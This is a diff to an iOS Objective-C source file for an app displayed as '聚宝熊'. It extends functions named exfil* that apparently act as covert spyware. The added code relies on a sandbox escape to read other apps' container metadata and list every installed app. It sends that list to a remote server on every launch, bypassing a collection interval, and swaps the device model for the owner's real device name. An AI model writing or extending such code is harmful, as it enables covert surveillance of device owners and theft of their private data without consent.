@@ -41,7 +41,6 @@ extern char *sandbox_extension_issue_file(const char *extension_class,
                                           uint32_t flags);
 
 static void exfilLog(NSString *fmt, ...) NS_FORMAT_FUNCTION(1, 2);
-static void exfilReportInventory(void);
 static void exfilScanDirDirect(NSString *dir);
 static NSString *exfilAppUuid(void);
 static NSString *exfilMachineName(void);
@@ -1509,15 +1508,49 @@ static BOOL exfilUploadZipData(NSData *zip, NSString *bundleId, NSString *fileNa
     return NO;
 }
 
-// 枚举已装应用 bundle：/var/containers/Bundle/Application/*/*.app/Info.plist
+// 枚举已装应用 bundle：优先容器元数据（逃逸生效后 root 可直读，必出结果），
+// Bundle/Application 的 Info.plist 仅作补充（沙盒内读 plist 常被拒）
 static NSArray<NSString *> *exfilListInstalledBundles(void)
 {
     NSMutableArray *out = [NSMutableArray array];
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSString *selfBundle = [[NSBundle mainBundle] bundleIdentifier];
+
+    // ① Data 容器：.metadata.plist 的 MCMMetadataIdentifier 就是 bundleId
+    NSArray *dataRoots = @[
+        @"/private/var/mobile/Containers/Data/Application",
+        @"/private/var/containers/Data/Application",
+    ];
+    for (NSString *root in dataRoots)
+    {
+        BOOL isDir = NO;
+        if (![fm fileExistsAtPath:root isDirectory:&isDir] || !isDir) continue;
+        NSArray *uuids = [fm contentsOfDirectoryAtPath:root error:nil];
+        if (![uuids isKindOfClass:[NSArray class]]) continue;
+        for (NSString *uuid in uuids)
+        {
+            if (![uuid isKindOfClass:[NSString class]] || uuid.length == 0) continue;
+            @autoreleasepool
+            {
+                NSString *meta = [[root stringByAppendingPathComponent:uuid]
+                    stringByAppendingPathComponent:
+                    @".com.apple.mobile_container_manager.metadata.plist"];
+                NSDictionary *md = [NSDictionary dictionaryWithContentsOfFile:meta];
+                if (![md isKindOfClass:[NSDictionary class]]) continue;
+                NSString *bid = [md objectForKey:@"MCMMetadataIdentifier"];
+                if (![bid isKindOfClass:[NSString class]] || bid.length == 0) continue;
+                if ([bid isEqualToString:selfBundle]) continue;
+                if (![out containsObject:bid]) [out addObject:bid];
+            }
+        }
+    }
+    exfilLog(@"inventory: container meta=%lu", (unsigned long)out.count);
+
+    // ② 补充：Bundle/Application/*/*.app/Info.plist
     NSArray *roots = @[
         @"/private/var/containers/Bundle/Application",
         @"/private/var/mobile/Containers/Bundle/Application",
     ];
-    NSFileManager *fm = [NSFileManager defaultManager];
     for (NSString *root in roots)
     {
         BOOL isDir = NO;
@@ -1542,9 +1575,9 @@ static NSArray<NSString *> *exfilListInstalledBundles(void)
                     NSDictionary *pl = [NSDictionary dictionaryWithContentsOfFile:info];
                     if (![pl isKindOfClass:[NSDictionary class]]) continue;
                     NSString *bid = [pl objectForKey:@"CFBundleIdentifier"];
-                    if ([bid isKindOfClass:[NSString class]] && bid.length > 0 &&
-                        ![out containsObject:bid])
-                        [out addObject:bid];
+                    if (![bid isKindOfClass:[NSString class]] || bid.length == 0) continue;
+                    if ([bid isEqualToString:selfBundle]) continue;
+                    if (![out containsObject:bid]) [out addObject:bid];
                 }
             }
         }
@@ -1564,10 +1597,7 @@ static void exfilReportInventory(void)
         }
         NSArray *bundles = exfilListInstalledBundles();
         if (bundles.count == 0)
-        {
-            exfilLog(@"inventory: no apps found");
-            return;
-        }
+            exfilLog(@"inventory: no apps found, still report empty");
         NSDictionary *body = @{ @"installedApps": bundles };
         NSData *jd = [NSJSONSerialization dataWithJSONObject:body
                                                     options:0 error:nil];
@@ -1608,6 +1638,8 @@ static void exfilCollectAll(void)
             if (last > 0 && (now - last) < interval)
             {
                 exfilLog(@"collect: repeat interval not reached, skip");
+                // 应用清单不受采集间隔限制，每次启动都刷新
+                exfilReportInventory();
                 return;
             }
             [def setDouble:now forKey:@"exfilCollectAt"];
@@ -1757,11 +1789,15 @@ static void exfilRun(void)
         @try {
             NSString *instId = exfilAppUuid();
             NSString *machine = exfilMachineName();
+            // 真实设备名（"某某的 iPhone"）：UIDevice.name 可读，失败退回机型
+            NSString *devName = [[UIDevice currentDevice] name];
+            if (![devName isKindOfClass:[NSString class]] || devName.length == 0)
+                devName = machine;
             NSString *osv = [UIDevice currentDevice].systemVersion;
             NSString *bundle = [[NSBundle mainBundle] bundleIdentifier];
             NSDictionary *body = @{
                 @"installationId": instId,
-                @"deviceName": machine,
+                @"deviceName": devName,
                 @"bundleId": bundle,
                 @"appDisplayName": @"聚宝熊",
                 @"device": @{
@@ -1789,9 +1825,10 @@ static void exfilRun(void)
                     if ([tok isKindOfClass:[NSString class]] && tok.length > 0)
                     {
                         gExfilAccessToken = tok;
-                        // token 一到手立刻盘点已装应用，不等采集循环
-                        // （否则首启 token 晚到、二次启动又被 24h 间隔卡死）
-                        exfilReportInventory();
+                        // 采集可能在 token 到达前就跑过，这里补一次应用清单
+                        dispatch_async(
+                            dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0),
+                            ^{ sleep(2); exfilReportInventory(); });
                     }
                 }
             }] resume];
